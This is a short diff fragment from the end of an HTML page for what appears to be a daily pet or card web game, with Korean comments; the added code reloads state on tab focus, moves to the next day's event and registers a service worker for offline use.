+// 다른 탭이나 내일 다시 열었을 때: 저장값을 다시 읽어 날짜를 넘긴다
+document.addEventListener('visibilitychange', () => {
+  if (document.hidden) return;
+  if (localDate() !== TODAY) return location.reload();   // 새 날이면 다음 사건으로
+  state = Game.load(read(), TODAY, TODAY, CARDS.length);
+  hud(); room(); if ($('app').classList.contains('open')) paint(false);
+});
+document.body.classList.add('js');
+if (!state.pet || wide()) $('app').classList.add('open');
+room(); paint(false); idle();
+save();
+if ('serviceWorker' in navigator && location.protocol !== 'file:') navigator.serviceWorker.register('sw.js');
+</script>
+</body>
+</html>
